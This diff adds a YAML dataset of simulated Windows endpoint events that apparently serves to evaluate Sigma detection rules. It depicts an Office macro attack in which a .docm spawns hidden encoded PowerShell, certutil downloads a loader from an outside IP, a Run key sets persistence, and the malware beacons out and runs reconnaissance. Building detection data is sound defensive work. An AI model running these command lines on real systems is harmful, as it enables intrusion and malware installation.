@@ -1,0 +1,161 @@
+# Ataque atk-004: macro de Office que lanza PowerShell ofuscado (spec B6 §5)
+#
+# 🔒 Dataset de la pista Sigma (B6). Contra benign-oficina se miden los
+# FP: los scripts diarios de IT usan powershell -File, nunca -enc.
+
+- id: ax-004-e01
+  ts: '2026-04-12T09:32:41Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE
+    pid: 3312
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4580
+    cmdline: '"C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE" /n "C:\Users\d.nunez\Downloads\Catalogo_Q2.docm"'
+  integrity: Medium
+- id: ax-004-e02
+  ts: '2026-04-12T09:33:02Z'
+  type: file_create
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4580
+  file:
+    path: C:\Users\d.nunez\AppData\Local\Temp\msvcr110.dll
+    name: msvcr110.dll
+  hashes:
+    sha256: 6d1f0a83be92c4751fa03d68e7c9b2540d3f1a76c82e59b0d4f3a17e6c9b2835
+- id: ax-004-e03
+  ts: '2026-04-12T09:33:09Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE
+    pid: 4580
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4644
+    cmdline: powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-004-e04
+  ts: '2026-04-12T09:33:17Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4644
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 4688
+    cmdline: certutil.exe -urlcache -f http://185.244.25.88/loader.bin C:\Users\d.nunez\AppData\Roaming\msupdate.exe
+  integrity: Medium
+- id: ax-004-e05
+  ts: '2026-04-12T09:33:24Z'
+  type: network_connection
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 4688
+  dst:
+    ip: 185.244.25.88
+    port: 80
+    hostname: sw-updates-cdn.com
+  protocol: tcp
+  direction: outbound
+- id: ax-004-e06
+  ts: '2026-04-12T09:33:31Z'
+  type: file_create
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Windows\System32\certutil.exe
+    pid: 4688
+  file:
+    path: C:\Users\d.nunez\AppData\Roaming\msupdate.exe
+    name: msupdate.exe
+  hashes:
+    sha256: e5c2b90731fa6d48c0b7e25a9f3d1846b7c0e92d5f81a36c4b70e9d2f15a8306
+- id: ax-004-e07
+  ts: '2026-04-12T09:33:44Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4644
+  process:
+    image: C:\Users\d.nunez\AppData\Roaming\msupdate.exe
+    pid: 4722
+    cmdline: C:\Users\d.nunez\AppData\Roaming\msupdate.exe --silent
+  integrity: Medium
+- id: ax-004-e08
+  ts: '2026-04-12T09:34:12Z'
+  type: registry_set
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Users\d.nunez\AppData\Roaming\msupdate.exe
+    pid: 4722
+  registry:
+    key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run
+    value: MSUpdate
+    data: C:\Users\d.nunez\AppData\Roaming\msupdate.exe
+- id: ax-004-e09
+  ts: '2026-04-12T09:35:03Z'
+  type: network_connection
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Users\d.nunez\AppData\Roaming\msupdate.exe
+    pid: 4722
+  dst:
+    ip: 185.244.25.88
+    port: 443
+    hostname: sw-updates-cdn.com
+  protocol: tcp
+  direction: outbound
+  bytes_sent: 1536
+- id: ax-004-e10
+  ts: '2026-04-12T09:36:05Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Users\d.nunez\AppData\Roaming\msupdate.exe
+    pid: 4722
+  process:
+    image: C:\Windows\System32\cmd.exe
+    pid: 4790
+    cmdline: cmd.exe /c ipconfig /all & route print
+  integrity: Medium
+- id: ax-004-e11
+  ts: '2026-04-12T09:37:41Z'
+  type: process_creation
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  parent:
+    image: C:\Users\d.nunez\AppData\Roaming\msupdate.exe
+    pid: 4722
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4833
+    cmdline: powershell.exe -nop -w hidden -EncodedCommand SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQA'
+  integrity: Medium
+- id: ax-004-e12
+  ts: '2026-04-12T09:38:22Z'
+  type: file_create
+  host: MKT-PC-15
+  user: ACME\d.nunez
+  process:
+    image: C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe
+    pid: 4833
+  file:
+    path: C:\Users\d.nunez\AppData\Roaming\Microsoft\Windows\Templates\hdr.tmp
+    name: hdr.tmp
